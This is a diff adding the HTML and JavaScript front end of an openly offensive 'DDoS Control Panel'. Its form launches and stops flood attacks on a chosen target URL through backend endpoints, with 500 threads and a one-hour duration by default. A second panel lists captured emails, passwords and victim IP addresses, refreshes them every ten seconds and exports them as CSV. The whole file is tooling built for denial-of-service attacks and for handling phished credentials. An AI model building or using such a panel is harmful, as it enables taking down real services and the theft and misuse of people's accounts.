@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DDoS Control Panel</title>
+    <style>
+        body { font-family: Arial, sans-serif; margin: 0; padding: 20px; background: #1a1a1a; color: white; }
+        .container { max-width: 1200px; margin: 0 auto; }
+        .card { background: #2d2d2d; padding: 20px; border-radius: 8px; margin-bottom: 20px; }
+        .stats { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 15px; margin-bottom: 20px; }
+        .stat-card { background: #3d3d3d; padding: 15px; border-radius: 6px; text-align: center; }
+        table { width: 100%; border-collapse: collapse; background: #2d2d2d; }
+        th, td { padding: 12px; text-align: left; border-bottom: 1px solid #444; }
+        th { background: #333; }
+        .btn { background: #e74c3c; color: white; border: none; padding: 10px 20px; border-radius: 4px; cursor: pointer; margin: 5px; }
+        .btn-start { background: #27ae60; }
+        .btn-stop { background: #e74c3c; }
+        input, textarea { width: 100%; padding: 10px; margin: 5px 0; background: #333; border: 1px solid #555; color: white; border-radius: 4px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🚀 DDoS Control Panel</h1>
+        
+        <div class="stats">
+            <div class="stat-card">
+                <h3>Captured Accounts</h3>
+                <div id="accountCount">0</div>
+            </div>
+            <div class="stat-card">
+                <h3>Attack Status</h3>
+                <div id="attackStatus">Inactive</div>
+            </div>
+            <div class="stat-card">
+                <h3>Active Threads</h3>
+                <div id="activeThreads">0</div>
+            </div>
+        </div>
+
+        <div class="card">
+            <h2>🎯 DDoS Attack Control</h2>
+            <div>
+                <input type="url" id="targetUrl" placeholder="Target URL (http://example.com)" required>
+                <input type="number" id="threadCount" placeholder="Threads (default: 500)" value="500">
+                <input type="number" id="duration" placeholder="Duration in seconds (default: 3600)" value="3600">
+                <button class="btn btn-start" onclick="startAttack()">Start DDoS Attack</button>
+                <button class="btn btn-stop" onclick="stopAttack()">Stop Attack</button>
+            </div>
+        </div>
+
+        <div class="card">
+            <h2>📧 Captured Credentials</h2>
+            <button class="btn" onclick="loadCredentials()">Refresh</button>
+            <button class="btn" onclick="exportCSV()">Export CSV</button>
+            <div style="max-height: 400px; overflow-y: auto; margin-top: 15px;">
+                <table id="credentialsTable">
+                    <thead>
+                        <tr>
+                            <th>Email</th>
+                            <th>Password</th>
+                            <th>Timestamp</th>
+                            <th>IP Address</th>
+                        </tr>
+                    </thead>
+                    <tbody id="credentialsBody">
+                    </tbody>
+                </table>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        async function loadCredentials() {
+            try {
+                const response = await fetch('/api/credentials');
+                const credentials = await response.json();
+                
+                document.getElementById('accountCount').textContent = credentials.length;
+                
+                const tbody = document.getElementById('credentialsBody');
+                tbody.innerHTML = '';
+                
+                credentials.forEach(cred => {
+                    const row = tbody.insertRow();
+                    row.insertCell(0).textContent = cred.email;
+                    row.insertCell(1).textContent = cred.password;
+                    row.insertCell(2).textContent = new Date(cred.timestamp).toLocaleString();
+                    row.insertCell(3).textContent = cred.ip;
+                });
+            } catch (error) {
+                console.error('Error loading credentials:', error);
+            }
+        }
+
+        async function startAttack() {
+            const targetUrl = document.getElementById('targetUrl').value;
+            const threads = document.getElementById('threadCount').value || 500;
+            const duration = document.getElementById('duration').value || 3600;
+            
+            if (!targetUrl) {
+                alert('Please enter target URL');
+                return;
+            }
+            
+            try {
+                const response = await fetch('/api/start-attack', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        target_url: targetUrl,
+                        threads: parseInt(threads),
+                        duration: parseInt(duration)
+                    })
+                });
+                
+                const result = await response.json();
+                alert(result.message);
+                updateAttackStatus();
+            } catch (error) {
+                alert('Error starting attack: ' + error.message);
+            }
+        }
+
+        async function stopAttack() {
+            try {
+                const response = await fetch('/api/stop-attack', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' }
+                });
+                
+                const result = await response.json();
+                alert(result.message);
+                updateAttackStatus();
+            } catch (error) {
+                alert('Error stopping attack: ' + error.message);
+            }
+        }
+
+        async function updateAttackStatus() {
+            try {
+                const response = await fetch('/api/attack-status');
+                const status = await response.json();
+                
+                document.getElementById('attackStatus').textContent = status.status;
+                document.getElementById('activeThreads').textContent = status.threads || 0;
+            } catch (error) {
+                console.error('Error updating status:', error);
+            }
+        }
+
+        function exportCSV() {
+            // Simple CSV export implementation
+            window.open('/data/captured_accounts.csv', '_blank');
+        }
+
+        // Auto refresh every 10 seconds
+        setInterval(() => {
+            loadCredentials();
+            updateAttackStatus();
+        }, 10000);
+
+        // Initial load
+        loadCredentials();
+        updateAttackStatus();
+    </script>
+</body>
+</html>
